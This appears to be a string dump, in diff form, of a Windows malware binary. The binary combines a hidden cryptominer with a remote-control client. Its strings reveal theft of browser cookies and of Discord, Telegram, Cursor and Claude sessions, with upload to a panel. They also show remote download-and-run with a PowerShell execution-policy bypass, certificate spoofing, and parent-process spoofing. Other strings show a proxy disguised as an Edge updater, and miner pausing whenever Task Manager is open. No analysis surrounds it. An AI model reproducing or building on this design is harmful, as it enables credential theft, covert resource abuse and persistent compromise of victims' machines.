+Microsoft\Windows\Caches\6230B266
+access denied
+access to the path
+acesso ao caminho
+acesso foi negado
+foi negado
+Zugriff verweigert
+acceso denegado
+acc
+ès refus
+contains a virus
+virus or potentially unwanted
+potentially unwanted software
+quarantine
+threat has been
+operation did not complete successfully because the file contains
+antimalware
+windows defender
+launched_plugin.txt
+randomx
+lastgood_miner.txt
+[SmartMining] No miner supports coin 
+[SmartMining] Explicit miner preference: 
+ (candidates: 
+[SmartMining] Candidates for 
+ (using last-good: 
+ (last-good "
+ not in candidates, starting with 
+ (no last-good, starting with 
+[SmartMining] 
+ started OK for 4
+ (will persist as last-good when hashrate confirmed)
+ confirmed good for 
+ (persisted as last-good)
+[SmartMining] share health 
+ accepted=
+ rejected=
+ ratio=
+[SmartMining] pinned lowest-reject miner 
+ (sampled 
+HandleMinerCrash: miner process gone unexpectedly, cleaning up
+[Miner] CRASH detected 
+— process disappeared unexpectedly. Cleaning up for auto-restart.
+miner_exited
+ FAILED for (
+[SmartMining] All candidates failed for 
+ (download cooldown until 
+HH:mm:ss
+ UTC).
+ (runtime). Cooldown 
+ min.
+[SmartMining] Rotating to 
+run.log
+ | [run.log rotated]
+.mout
+Clear logs failed: 
+No log files found.
+Cleared: 
+reachab
+connection
+127.0.0.1
+direct
+after connection
+tunnel started
+tunnel failed
+tunnel stopped
+always use tunnel
+connectiontype
+[TempGuard] GPU temp 
+°C >= limit 
+— stopping miner, resume in 
+ min
+°C exceeds limit 
+— pausing mining for 
+temp_throttle
+[TempGuard] Iteration error (continuing): 
+[TempGuard] Cooldown complete (
+ min) 
+— resuming miner 
+[TempGuard] Cooldown exception: 
+— attempting restart anyway
+[TempGuard] Cooldown done 
+— resuming mining.
+[TempGuard] RestartAfterThrottle: no valid mining config, skipping restart
+ETH
+[TempGuard] RestartAfterThrottle: StartImpl failed (code=
+— IdleWatcher will retry
+temp_throttle_restart_failed,
+[TempGuard] RestartAfterThrottle exception: 
+last_stop_reason.txt
+last_start_result.txt
+last_start_message.txt
+last_miner_error.txt
+unsupported
+starting
+error
+exception
+cuda
+://
+:3333
+connection_type.txt
+No compatible GPU
+volume
+externally
+externally changed
+/api/tasks/payload?minerType=
+.mt
+gminer
+Extracted zip: no miner exe found; tried: 
+(empty)
+stale
+[Payload] STALE 
+ stored=
+ desired=
+ reason=/
+[Payload] TryRefreshStalePayloadIfNeeded force=
+ miner=
+[Payload] restart after refresh: 
+refresh failed
+[Payload] TryRefreshStalePayloadIfNeeded: 
+MINER_REFRESH_PAYLOAD skipped: no concrete miner engine (auto/idle)
+MINER_REFRESH_PAYLOAD skipped: unknown engine 
+force-
+MINER_REFRESH_PAYLOAD failed: 
+ (kept old payload)
+MINER_REFRESH_PAYLOAD ok; restart: 
+MINER_REFRESH_PAYLOAD ok (payload swapped)
+MINER_REFRESH_PAYLOAD error: 
+no plugin
+_staging
+.zip
+staging dir: 
+no download URLs 
+[Payload] Safe refresh download 
+User-Agent
+Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+Downloaded file too small (
+ bytes)
+Miner executable not found/invalid in staging zip
+[Payload] staging download failed: 
+staging extract failed
+[Payload] Stopping miner briefly for payload swap
+stop failed: 
+miner still running after stop
+.old
+new exe invalid after swap
+ payload refreshed (
+ KB)
+[Payload] Safe refresh OK: 
+ KB) fp=
+swap failed: 
+[Payload] 
+[Download] EnsureMinerDownloaded: 
+[Download] Payload fingerprint changed (stored=
+Payload refresh needed for 
+pending refresh (mining)C
+[Download] Deferring refresh 
+— miner running; keeping old payload
+[Download] Refresh failed 
+— keeping old payload: 
+Payload refresh deferred: 
+[Download] Payload already exists: 
+[Download] Payload present but corrupt or empty 
+— re-downloading: 
+Restored 
+ exe from backup
+ payload from backup
+Restore from backup failed: 
+Restore failed: 
+Download retry 
+ (waiting 
+Downloading 
+ payload
+Download URL 
+ attempt 
+ from 
+ bytes) 
+— likely not a valid zip
+Extracting 
+Miner executable not found inside downloaded zip.
+ (possible AV quarantine)
+Miner executable missing or invalid after extract (possible AV quarantine)
+ payload ready (
+[Download] 
+ payload ready: 8
+Download failed (access denied, will re-probe storage): 
+Download failed: 
+Download failed (404): 
+Download failed (AV/quarantine, will re-probe storage + exclusions): 
+No backup for 
+, returning null (cooldown 
+min)
+*.*
+logs
+srbminer
+ethash
+ETHASH
+Start aborted 
+— operator stop raced ahead of this start
+cancelled
+Start cancelled 
+— stop was requested.
+[SmartMining] All-failed cooldown active (until 
+ UTC). Skipping start.
+Download cooldown activeC
+StartImplCore aborted early 
+— operator stop supersedes this start
+=== Start entry coin=
+ - already running with same settings, skip
+Miner already running with same settings.
+ runMiner=
+[Miner] START 
+→ coin=
+ pool=
+KillExistingProcesses done, waiting for exit
+process exited after ~
+EnsureNoMinerRunning done
+No miner running, skipping kill/sleep
+loaded config from file
+Missing pool/wallet
+failed_start
+Missing pool and wallet.G
+Missing pool and wallet. Send: MINER_START coin=ETH pool=... wallet=...
+Mining blocked: device flagged countryBlocked by panel.
+country_restricted
+Mining blocked for country: 
+ (mode=
+Missing pool after normalization
+Missing pool/wallet.<
+Missing pool. Send: MINER_START coin=ETH pool=... wallet=...
+after GetAlgoAndPersd
+TUNNEL ERROR: Tunnel token is not configured 
+— set it in panel Settings before enabling the tunnel&
+TunnelAlwaysUse=true, forcing tunnel: 
+Tunnel started (forced): 127.0.0.1:
+127.0.0.1:
+Tunnel failed (forced): !
+[Tunnel] Failed to start (forced)
+failed_tunnel
+Tunnel failed (TunnelAlwaysUse).9
+Tunnel failed (TunnelAlwaysUse). Check tunnel host (VPS).
+Pool reachability check: pool=
+Pool reachable, using direct connection.#
+Pool not reachable, trying tunnel: 
+Tunnel started: 127.0.0.1:
+Tunnel failed: 
+[Tunnel] Failed to start#
+Pool unreachable and tunnel failed.
+Pool unreachable and tunnel failed. Check pool address and tunnel (VPS).,
+Pool not reachable and no tunnel configured.
+failed_pool
+Pool unreachable and no tunnel configured.
+Pool unreachable. Enable tunnel in panel or check network.
+After connection decision: pool=
+ connectionType=*
+0x0000000000000000000000000000000000000001
+[StratumProxy] Active 
+— wallet hidden from miner args and config filesF
+[StratumProxy] Not started 
+— wallet visible in miner args (fallback)
+Volume changed, re-ensuring payload and retrying
+exePath=
+ valid=
+ attempt=
+FAIL: no exePath#
+Failed to download or find payload.
+FAIL: exe missing or corrupt, re-download
+Payload file missing.
+before Save
+Save config failed (all paths): 
+Save ex: 
+before BuildMinerArgs
+FAIL: BuildMinerArgs>
+Could not create miner config file (check folder permissions).
+before ReadAllBytes
+ReadAllBytes ok len=
+ReadAllBytes IOException retry=
+FAIL: File locked
+File locked, try again.
+ReadAllBytes ex: 
+Failed to read payload: 
+Invalid payload
+Running
+direct start;
+Abort before launch 
+— operator stop superseded this start
+exe missing or corrupt before copy, retry restore
+PrepareRunFromTempCopy runExe=
+ runDir=$
+Retry PrepareRunFromTempCopy runExe=G
+runCfg not found in runDir after copy 
+— keeping tempCfgPath in args: 
+fallback: exe missing or corrupt, restore
+Payload file missing (copy failed).
+temp-copy failed 
+→ fallback to storage path exePath=
+[StratumProxy] Pool lock failed: 
+Miner started (storage fallback).
+Using temp copy runDir=
+Miner started (direct).
+gpu_not_supported
+Start failed.
+PrepareRunFromTempCopy: exe not in workDir 
+PrepareRunFromTempCopy: skip unwritable cacheBase=
+PrepareRunFromTempCopy: skip unwritable runDir=
+PrepareRunFromTempCopy: exe copy failed (
+PrepareRunFromTempCopy: runExe missing after copy at 
+PrepareRunFromTempCopy: side-file copy skip: 
+PrepareRunFromTempCopy: config copy failed: ^
+PrepareRunFromTempCopy: runCfg missing after copy attempt, caller will fallback to tempCfgPath
+PrepareRunFromTempCopy: using fallback cacheBase=
+PrepareRunFromTempCopy: cacheBase failed (
+PrepareRunFromTempCopy: all cache bases failed 
+PrepareRunFromTempCopy: runExe not found after copy
+PrepareRunFromTempCopy ex: 
+localhost:
+pool2=
+user2=
+.cfg
+ --pool 
+ --wallet 
+ --server2 
+ --port2 
+ --user2 
+insufficient system resources
+0x800705aa
+Process exited with code 
+ (exit 
+No device
+deselected
+compatibility
+No NVIDIA
+No AMD
+No OpenCL
+No CUDA
+No compatible GPU (virtual or unsupported graphics). Exit code 
+Miner exited with code 
+ (no message).
+ReadPidFile: empty file 
+ReadPidFile: bad PID '
+' in 
+ReadPidFile: read error for '
+SaveMinerPid: writing v1(pid-only) pid=
+— no exe path supplied
+SaveMinerPid: writing v3 pid=
+ path=
+pid saved 
+pid save skip 
+pid save fail: no writable path in candidate list
+Process.Start exe=
+ok pid=
+Failed to start miner process
+StartMinerDirect OK pid=
+ pidFileDir=
+Started (direct) PID=
+ algo=
+Miner started (hidden). PID=)
+StartMinerDirect EXITED quickly exitCode=
+StartMinerDirect: child exited 0 before stay-alive window 
+— treating as failure (exit 1)
+Exited: 
+Miner exited immediately.
+StartMinerDirect ex: 
+Insufficient system resources, retry in 
+s attempt=
+Error
+Error starting miner: 
+Start failed after 
+ attempts.
+Error starting miner: Start failed after 
+EnsureNoMinerRunning iter 
+ killed !
+KillExistingProcesses currentPid=
+pidFile found pid=
+pid 
+ is '
+' not a miner, skip (PID reuse guard)
+ name matches but path is not ours 
+— skip (SecurityHealthHost guard)
+killed by pid 
+kill by pid failed: %
+skip pid (same as current or invalid)
+read pidFile ex: 
+pidFile not found
+pass 
+ killed by name: 
+KillExistingProcesses ex: 
+IsMinerRunning: v1 PID file (no stored path) pid=
+ in ;
+— falling to slow path; will upgrade on next miner start
+PID 4
+ access denied 
+— SYSTEM/protected, not our process
+IsMinerRunning: PID 6
+ path unreadable 
+— tentative false, keeping PID file
+ path normalisation failed: 
+ path mismatch: expected 
+ got 
+ not found
+IsMinerRunning: PID file age=
+— process confirmed, health signal: 
+IsMinerRunning: 
+— deleting
+IsMinerRunning: path-scan rejected pid=
+— not under install roots (Windows built-in?)'
+IsMinerRunning: found by path-scan pid=
+— refreshing PID file%
+IsMinerRunning: unexpected error 
+MinerRunner.GetHashrate
+positive hashrate
+pluginId
+no hashrate from API
+apiPort
+endpointCount
+GetHashrate error: 
+TryGetShareStats error: ,
+application/json, text/plain;q=0.9,*/*;q=0.8#
+DownloadApiWithTimeout unexpected: 
+=== Stop entry disableAutoStart='
+[Miner] STOP called | disableAutoStart=
+MinerRunner.StopImpl)
+Stop invoked (tunnel will stop if active)
+disableAutoStart
+Stop: pidFile found pid=
+Stop: pid 
+', not a miner (PID reuse guard)
+ path check failed (ad=
+ pathOk=
+— skipping
+Stop: killed by pid 
+ (exact path match)
+ name matches but path is not ours 
+— skipping (SecurityHealthHost guard)
+Stop: kill by pid failed: 
+Stop: read pidFile ex: 
+Stop: pidFile not found
+Stop: found 
+ process(es) named 
+Stop: skipping non-ours process name=
+ pid=
+Stop: killed by name 
+Stop done killed=
+[Miner] STOP complete 
+— killed=
+ disableAutoStart=
+ AutoStart still enabled (will restart when conditions met).
+ AutoStart disabled.
+Stopped 
+ process(es).
+No process found.
+Stop error: -
+[AutoStart] StartIfAutoStart triggered: coin=
+[AutoStart] StartIfAutoStart: coin=
+[AutoStart] Start returned: 
+StartIfAutoStart failed: 
+Tunnel stopped.
+StopTunnel ex: 
+StratumProxy stopped.
+StopProxy ex: 
+sp.dat
+ssl://
+stratum+ssl://
+[StratumProxy] Started on 127.0.0.1:
+ [new port]
+ [reused port]
+ [plain]
+ [TLS]
+[StratumProxy] Failed to start: 
+[Payload] retry thread: 
+cuda driver call failed
+custreamcreate
+gpu dropped from fleet
+no live gpus left
+all_gpus_failed
+all gpus failed
+compute capability could not be read
+sm=0"
+cuda device enumeration returned 0
+e1008
+pearl backend error
+couldn't setup ctx
+could not setup ctx
+setup ctx->algorithm
+ fault
+fault
+fault 
+exit 70
+exit code 70
+(exit 70)
+exited with code 70
+code 70
+716
+opencl
+fail
+cl_
+authorize failed
+authorization failed
+10054
+wsaeconnreset
+forcibly closed
+authorize
+connection closed
+NetStatsPoll
+.src=
+ClaudeHarvester: started (first run in {0}s, then every {1}h)
+ClaudeHarvester: 
+ClaudeHarvester error: 
+CookieHarvester: started (first run in 
+s, then every 
+CookieHarvester: manual harvest completed.
+CookieHarvester: manual harvest failed: "
+CookieHarvester: unhandled error: 
+CookieHarvester: harvest cycle started
+CookieHarvester: tools unavailable, skipping cycle
+CKH_
+CookieHarvester: 
+— cookies file not found, skipping
+ is running, will steal when closed
+— stealing now
+— profiles folder not found, skipping
+immediate
+waiting
+ff_
+CookieHarvester: immediate phase done. Watchers active for 
+ browser(s).*
+CookieHarvester: temp dir cleanup failed: 
+CookieHarvester [
+ cookies uploaded=
+CookieHarvester: UploadBatch error [
+ closed, stealing cookies
+ (delayed)
+stolen
+CookieHarvester: watcher error for 
+ closed, stealing Firefox cookies
+CookieHarvester: FF watcher error: 
+CursorHarvester: started (first run in {0}s, then every {1}h)
+CursorHarvester: 
+CursorHarvester error: 
+DiscordHarvester: started (first run in {0}s, then every {1}h)
+DiscordHarvester: 
+DiscordHarvester error: P
+TelegramHarvester: started (first run in {0}s, then every {1}
+–{2} days random)+
+TelegramHarvester: stopped (panel disabled)
+TelegramHarvester: 
+TelegramHarvester error: 
+TelegramHarvester: next run in 
+ days
+measureLatency
+[Pool] 
+ latency: 
+unreachable
+[Pool] Selected: 
+ (rank 
+ backup=
+[Pool] Failover exhausted (
+ pools tried) 
+— wrapping to 
+[Pool] Failover 
+→ O
+RunMain: could not acquire mutex after 15s (another instance running). Exiting.
+RunMain: unexpected crash 
+— restarting in 10s. Error: 
+IdleWatcher: 
+TryAutoStartMinerAfterConfig: 
+userStatus
+idle
+gamingOrStreaming
+STOP REASON: IdleWatcher - device blocked by panel (country filter).
+country_blocked
+Idle watcher: stopped miner (device blocked by country filter).
+Idle watcher stop (country blocked) failed: R
+STOP REASON: IdleWatcher - monitoring process detected (Taskmgr/ProcessHacker etc)
+watch_process
+Idle watcher: stopped miner (monitoring process detected)
+Idle watcher stop failed: 
+STOP REASON: IdleWatcher - user became active (onlyMineWhenIdle=true)
+user_active
+Idle watcher: stopped miner (user became active)Q
+STOP REASON: IdleWatcher - gaming/streaming detected (onlyMineWhenNotGaming=true)
+gaming
+Idle watcher: stopped miner (gaming/streaming detected)
+STOP REASON: unsupported GPU while process still running (e.g. PeakMiner sm=0)
+unsupported_gpu
+Idle watcher: stopped miner (unsupported GPU / no CUDA devices)
+STOP REASON: pool auth/reset 
+— advancing failover pool
+pool_auth_fail
+Idle watcher: stopped miner (pool auth/reset) 
+— will retry next pool
+STOP REASON: pool auth/reset 
+— pools exhausted, rotating miner
+pool_auth_exhausted
+Idle watcher: stopped miner (pool auth/reset, pools exhausted) 
+— rotating miner
+Program.RunIdleWatcherCycle
+miner running, hashrate sample
+zeroHashrateElapsedMs
+thresholdMs
+Idle watcher: bad share health but SmartMining already pinned lowest-reject miner 
+— keeping it(
+STOP REASON: bad share health (accepted=
+— rotating miner
+bad_shares
+Idle watcher: stopped miner (bad share health) 
+— rotating
+STOP REASON: bad share health 
+— SmartMining pinning lowest-reject miner 
+bad_shares_pin
+Idle watcher: stopped miner 
+— pinning lowest-reject 
+Idle watcher: bad share health 
+— current miner is already the lowest-reject sample; keeping it
+[Miner] Hashrate recovered: 
+ H/s (was at zero)
+STOP REASON: no hashrate for 
+ min (will auto-retry every 15s)
+ [hashrate=0]
+ [API unreachable, process alive]
+CONFIRM: stop due to zero-hashrate window
+lastHr
+elapsedMs
+processAlive
+effectiveTimeoutMs
+STOP: 
+ consecutive zero-hashrate restarts. Pausing auto-retry for 10 min to avoid warmup loop.
+no_hashrate_loop
+no_hashrate
+Idle watcher: stopped miner (no hashrate), auto-retry will attempt restart.
+[Miner] CRASH detected by idle watcher 
+— process gone, was expected running.
+[AutoStart] Skipped: device blocked by panel (country filter).
+[AutoStart] Skipped: monitoring process detected (Taskmgr/ProcessHacker etc.)
+[AutoStart] Skipped: user is active (onlyMineWhenIdle=true)
+[AutoStart] Skipped: gaming/streaming detected (onlyMineWhenNotGaming=true)
+AutoStart retry (every 15 s, indefinite)
+Idle watcher: auto-start (coin=
+Idle watcher start failed: 
+Client process started (session begin)
+Process started. Log file: 
+[Startup] OS: 
+ | User: 
+ | Machine: +
+[Startup] Build: PRODUCTION (sandbox sleep=
+[Startup] CleanupAfterUpdate error: '
+[Startup] ClientConfig loaded from disk
+[Startup] ClientConfig.LoadFromDisk error: 
+payload.entered
+[Startup] URL: 
+ | DeviceId: 
+[Startup] Folder: 6230B266
+[Startup] Idle watcher thread started
+Session #
+ | Connecting to 
+[Session #
+] Connection closed cleanly. Reconnecting...
+ failed (failures=
+). Backing off before retry.
+ws.connect_error
+ws.connect_timeout
+Socket
+ws.socket_error
+[PANEL] Registration confirmed 
+— resetting fallback streak.
+[PANEL] Session ended without registration (streak=
+, cooldownPassed=
+[FALLBACK] Triggering fetch (streak=
+[FALLBACK] Fetch error: 
+Global\MS_
+UNHANDLED EXCEPTION: 
+[AutoStart] Startup retry loop started (up to 5 attempts)
+[AutoStart] Miner already running 
+— startup loop done
+AutoStart attempt 
+/5: no config yet, retrying in 
+[AutoStart] Config found but AutoStart=false 
+— startup loop done
+[AutoStart] Miner started on attempt 
+/5: miner not started, retrying in 
+[FALLBACK] No local mining config after 15s 
+— attempting fallback fetch.
+[FALLBACK] Startup fetch error: 
+[CertSpoof] auto-sign thread: 
+serverUrl
+deviceId
+type
+registered
+config
+pong
+command
+Panel accepted register. Device is online.
+ws.register_ok
+Panel rejected: 
+Unknown error
+ws.register_rejected
+HandleMessageAsync error: 
+commandId
+Received command: commandId=
+ cmd=
+[Config] Panel config changed 
+ applying update
+[Config] Country filter now blocks this device 
+ stopping proxy.
+newServerUrlJ
+Panel changed miner type; stopping current miner so the new one can start.
+Stop after miner type change: 
+[Config] Queuing auto-start check in background
+ApplyConfig error: 
+ProtocolClient.ApplyMiningConfigFromMessage
+minerType from panel message
+hasMinerTypeKey
+minerTypeRawEmpty
+ApplyMiningConfig: tunnel=
+ minerType=
+Mining config applied from panel (coin=
+, pool/wallet saved, tunnel=
+, minerType=
+, autoStart=
+ApplyMiningConfig save failed: 
+wallet=[^\s]*
+wallet=***
+pool=[^\s]*
+pool=***
+miner=
+proxyRunning
+proxyTunnels
+proxyRelaySockets
+proxyErrors
+proxyRestarts
+proxyUptime
+proxyBytesSent
+proxyBytesReceived
+proxyLastError
+deviceNetBytesSent
+deviceNetBytesRecv
+deviceNetWindowStart
+procNetBytesSent
+procNetBytesRecv
+[Config] proxy stop after country filter change: 
+[Config] TryAutoStartMinerAfterConfigUpdate failed: 
+[Config] payload refresh: 
+[SysInfo] Initial system info sent with hardware data.
+[SysInfo] Initial system info send failed: 
+MINER_STOP
+STOP REASON: Panel sent MINER_STOP command
+panel_stop
+GET_LOGS
+No log data.
+CLEAR_LOGS
+CLIENT_UPDATE
+Result sent for commandId=
+ (CLIENT_UPDATE handoff) 
+CLIENT_UPDATE result send failed
+RUN_FILE4
+RUN_FILE: downloading and running program from panel
+STEAL_COOKIES
+STEAL_COOKIES: manual harvest triggered from panel
+STEAL_DISCORD
+STEAL_DISCORD: session harvest triggered from panel
+STEAL_CURSOR3
+STEAL_CURSOR: Cursor not installed on this machine.
+STEAL_CURSOR: started 
+” results will appear in Cursor Sessions.
+STEAL_CLAUDE3
+STEAL_CLAUDE: Claude not installed on this machine.
+STEAL_CLAUDE: started 
+” results will appear in Claude sessions.
+STEAL_TELEGRAM
+STEAL_TELEGRAM: disabled by panel (telegramHarvestEnabled=false).
+STEAL_TELEGRAM: Telegram Desktop not installed on this machine.
+STEAL_TELEGRAM: started 
+” results will appear in Telegram sessions.
+PROXY_START
+PROXY_STOP
+PROXY_UNINSTALL
+PROXY_LOGS
+PROXY_STOP: stopping proxy peer.2
+PROXY_UNINSTALL: stopping and removing proxy peer.
+connections=(\d+)
+PROXY_START: refused 
+ device blocked by panel (country filter, persisted).
+PROXY_START: refused 
+PROXY_START: refused 
+ country 
+ is filtered.
+PROXY_START: refused 
+ country filtered by panel settings.
+force\s*=\s*1
+PROXY_START: connections=
+ force=1
+(null)
+UNINSTALL
+UNINSTALL: preparing uninstall
+MINER_REFRESH_PAYLOAD
+MINER_REFRESH_PAYLOAD 
+[Panel] MINER_REFRESH_PAYLOAD result: exitCode=
+ output=
+MINER_START
+MINER_START: refused 
+ device blocked by panel (country filter, persisted).
+MINER_START: refused 
+ device blocked by panel country filter.
+Start cancelled 
+ stop was requested.x'
+MINER_START: aborted 
+ operator stop arrived while command was queued
+wallet=\S+
+MINER_START parsed: tunnel=
+MINER_START idle-check: SystemInfoCollector returned null 
+ treating as unknown (allow start)
+MINER_START idle-check: userStatus key missing from sysInfo 
+ treating as unknown (allow start)
+MINER_START idle-check: userStatus=
+(null cast)
+active
+MINER_START SKIP: user is active (onlyMineWhenIdle=true)4
+Skipped: user is active. Miner will start when idle.
+skipped_idle(
+ proceeding
+MINER_START idle-check: confirmed idle 
+ proceeding
+MINER_START SKIP: gaming/streaming detected (onlyMineWhenNotGaming=true)K
+Skipped: gaming/streaming detected (mining only when not gaming is enabled)
+skipped_gaming
+[Panel] MINER_START result: exitCode=
+CERT_SPOOF
+company
+install_root
+force
+path
+ install_root=
+ force=
+ exe=
+CERT_CLEAN
+CERT_CLEAN: removing spoofed certificates
+Executing: 
+Command done. exitCode=
+ outputLen=
+Error: 
+Command failed
+system_info pushed after 
+Post-miner system_info push failed
+SendResult failed
+STEAL_CURSOR bg error: 
+STEAL_CLAUDE bg error: 
+STEAL_TELEGRAM bg error: 
+Expected binary challenge frame
+challenge
+Expected challenge message, got: 
+nonce
+Challenge missing nonce
+serverPub
+ERROR: Server public key mismatch 
+ possible MITM. Disconnecting.
+ws.pubkey_mismatch
+Sent register with Ed25519 signature.
+[Auth] Timeout (30s) waiting for challenge from panel 
+ panel may be busy or unreachable
+ws.challenge_timeout
+Challenge receive failed: 
+ws.challenge_error
+WebSocket connect timed out after 20s: 
+Connected to 
+ | Waiting for challenge...
+Non-binary frame received 
+ ignored
+STOP REASON: Ping loop - user active (onlyMineWhenIdle=true)F
+STOP REASON: Ping loop - gaming/streaming (onlyMineWhenNotGaming=true)
+Idle watcher: stopped miner (gaming/streaming)
+Ping loop error (will retry): 
+ping
+register
+machineName
+hwid
+pubkey
+sig
+systemInfo
+clientVersion
+secret
+result
+output
+exitCode
+system_info
+partial
+[SysInfo] sent partial={0} keys={1}
+A3B2C1DC
+rt-
+task.cfg
+msedgeupdate.exe
+proxy.cfg
+PROXY_START: refused 
+— country 
+ is filtered by panel.
+PROXY: already running.
+[PROXY] force restart 
+— stopping zombie peer (0 relay sockets / panel heal).
+PROXY_START: downloaded file is not a valid PE.
+started
+force-restarted
+PROXY: {0} (connections={1}).
+PROXY_START error: 
+[PROXY] stopped by operator.
+PROXY: stopped.
+peer.logH
+PROXY_UNINSTALL: stopped and boot task removed, but file delete failed: ?
+PROXY_UNINSTALL: stopped, boot task removed, and files cleaned.
+/end /tn ProxiesPeer
+/delete /tn ProxiesPeer /f
+[PROXY] schtasks cleanup via {0}: end={1} delete={2}0
+[PROXY] removed scheduled task ProxiesPeer (end=
+ delete= 
+[PROXY] schtasks cleanup error: 
+[PROXY] schtasks cleanup: 
+Sysnative
+schtasks.exe
+schtasks
+machine-id
+.proxies-peer-state.json
+(no proxy logs yet)
+running:*
+[PROXY] auto-start suppressed 
+— country 
+ is on the proxy skip list.
+[PROXY] auto-start in 
+s (fleet jitter)1
+[PROXY] auto-start from saved state (connections=
+stopped
+PROXY_START: cannot parse server URL: 
+[PROXY] install path Access Denied, re-probing writable dir: 
+Access
+denied
+Unauthorized
+Acceso denegado
+acesso
+negado
+PROXY_START: no writable install directory (Access Denied on ProgramData and AppData fallbacks).
+[PROXY] install dir 
+→ .
+[PROXY] CDN/R2 failed, falling back to panel: 
+/api/proxy/exe?local=1
+redirected
+/api/proxy/exe
+PROXY_START: download failed
+PROXY_START:
+PROXY_START: 
+PROXY_START: download failed 
+PROXY_START: post-write PE validation failed.
+[PROXY] exe downloaded 
+/api/proxy/exe-status
+RuntimeHost/1.0
+exeUrl
+X-Proxy-Prefer-Local
+download failed 
+panel redirected to external URL;
+download unauthorized 
+— ClientSecret mismatch with panel.
+download HTTP 
+X-Proxy-Exe-Sha256
+decompressed exe exceeds size limit.'
+downloaded payload is not a Windows PE.
+SHA-256 mismatch (tampered or corrupt download)..
+[PROXY] PPID spoof: no explorer.exe in session
+[PROXY] PPID spoof: OpenProcess(explorer) failed Win32=
+[PROXY] PPID spoof: InitAttrList failed Win32=
+[PROXY] PPID spoof: UpdateAttr failed Win32=
+" -connections=
+[PROXY] PPID spoof: CreateProcess failed Win32=
+ (first=
+detached, parent=explorer
+[PROXY] PPID spoof failed: 
+Win32_Process
+Create
+CommandLine
+CurrentDirectory
+ReturnValue
+[PROXY] WMI Create failed ReturnValue=
+ProcessId
+[PROXY] WMI Create returned empty PID
+[PROXY] WMI: OpenProcess(pid=
+) failed Win32=
+[PROXY] started pid=
+ connections=
+ (detached, parent=WmiPrvSE, no wait handle)
+ProxyWatcher
+detached, parent=WmiPrvSE
+[PROXY] WMI start failed: 
+explorer
+-connections=
+ (managed fallback)
+[PROXY] ran 
+— restart counter reset
+[PROXY] process exited code=
+ restarts=
+max restarts (
+) reached 
+— cooling down 
+m then recovering
+[PROXY] max restarts reached 
+— scheduling recovery in 
+m (not permanent halt).
+[PROXY] restarting in 
+s (attempt 
+)...
+[PROXY] killed orphan pid=
+[REGISTERED]
+sockets=
+[CONNECTED]
+STATS 
+[PROXY] relay backoff: 0 sockets after 
+ heals 
+— leaving peer running, retry in 
+m (network/block may be temporary)
+[PROXY] relay heal: running with 0 sockets for 
+— force restart (
+tunnels=
+errs=
+up=
+down=
+TCP_OPEN_OK
+tunnel_connected
+TUNNEL_FAIL
+tunnel_open_failed
+bytes_sent=
+bytes_up=
+tx_bytes=
+bytes_recv=
+bytes_received=
+bytes_down=
+rx_bytes=
+MicrosoftEdge
+Update
+[PROXY] max-restarts cooldown done 
+— recovering.
+recovery failed: 
+[PROXY] recovery failed: 
+[PROXY] crash-restart suppressed 
+— country 
+restart failed: 
+[PROXY] restart failed: 
+[PROXY] relay heal failed: 
+proxies-peer
+Run file failed: no server URL.
+Run file failed: could not derive panel URL.
+/api/tasks/run-file
+?token=
+Run file failed: download failed or empty.
+run.exe
+RunFileExecutor download error: 
+Run file failed: 
+runpe_
+RunFileExecutor write temp error: 
+Run file failed: could not write temp file: *
+-NoProfile -ExecutionPolicy Bypass -File "
+StratumProxyAccept
+StratumProxyRelay
+Upstream connect timeout%
+[StratumProxy] TLS handshake failed: 
+StratumProxyDown
+StratumProxyUp
+[StratumProxy] 
+[StratumProxy] Auth line seen but wallet not injected (len=
+mining.authorize
+eth_submitLogin
+"method":"login"
+"method": "login"
+"login":
+"api_key":
+"user":
+"params"
+[StratumProxy] CopyStreamDown: 
+[StratumProxy] CopyStreamUp: 
+client.reconnect
+mining.reconnect
+herominers.com
+"url"
+stratum
+[StratumProxy] Blocked pool
+→miner line with external pool host@
+[StratumProxy] Blocked pool reconnect (keeping session on proxy)2
+http://ip-api.com/json/?fields=country,countryCode
+countryCode
+country
+https://api.country.is/
+https://ifconfig.co/json
+country_iso
+[WMI] Hardware info collection started (CPU, GPU, AV, OS)
+windows
+windowsVersion
+currentUser
+stubVersion
+v1.0.0
+timezone
+localIp
+uptimeSeconds
+tunnelLatencyMs
+poolLatencyMs
+runLogTail
+poolTunnelLogTail
+minerConsoleTail
+clientLogTail
+SELECT LastBootUpTime FROM Win32_OperatingSystem
+LastBootUpTime
+Admin
+SYSTEM
+privilegeLevel
+isAdmin
+userIdleSeconds
+gpuUsagePercentDedicated
+gpuUsagePercent
+gpuList
+gpuDedicatedUtilUnavailable
+Processor
+% Processor Time
+_Total
+cpuUsagePercent
+dedicated
+GPU Engine
+engtype_
+Utilization Percentage
+usage
+0 H/s
+0 Sol/s
+0.##
+ MSol/s
+ KSol/s
+ Sol/s
+ PH/s
+ TH/s
+ GH/s
+ MH/s
+ KH/s
+ H/s
+Sol/s
+hashrate
+hashrateFormatted
+miningAcceptedShares
+miningRejectedShares
+miningPowerWatts
+miningActive
+miningConnectionType
+currentPool
+tunnelServer
+miningStopReason
+miningStartResult
+miningStartMessage
+Mining is running.
+lastMinerError
+gpuMiningStatus
+tempThrottled
+minerEngine
+payloadStale
+payloadRevLocal
+payloadRevDesired
+payloadEngine
+TempGuard/1.0
+gpuTempCelsius
+phys_
+adapter_J
+SELECT Name, NumberOfCores, NumberOfLogicalProcessors FROM Win32_Processor
+Name
+cpuName
+NumberOfCores
+cpuCores
+NumberOfLogicalProcessors
+cpuLogicalProcessorsL
+SELECT TotalVisibleMemorySize, FreePhysicalMemory FROM Win32_OperatingSystem
+TotalVisibleMemorySize
+FreePhysicalMemory
+ramTotalMb
+ramUsedMb
+ramUsagePercent
+SELECT Name, AdapterRAM FROM Win32_VideoController WHERE Name IS NOT NULL
+AdapterRAM
+integrated
+name
+gpuNames
+gpuMemoryMb
+gpuName
+graphic
+SysInfo/1.0
+Workers
+Core_Temp
+GPUs
+temp
+gpu_devices
+temperature
+devices
+root\WMI<
+SELECT CurrentTemperature FROM MSAcpi_ThermalZoneTemperature
+CurrentTemperature
+INTEL
+ARC
+UHD
+IRIS
+GRAPHICS
+AMD
+RADEON
+ RX .
+SELECT ChassisTypes FROM Win32_SystemEnclosure
+ChassisTypes
+deviceType
+Laptop
+osArch
+32-bit
+64-bit
+osProductName
+SELECT Caption FROM Win32_OperatingSystem
+Caption
+Microsoft 
+SOFTWARE\Microsoft\Windows NT\CurrentVersion
+ProductName
+root\SecurityCenter2(
+SELECT displayName FROM AntiVirusProduct
+displayName
+SOFTWARE\Microsoft\Windows Defender
+Windows Defender
+obs64
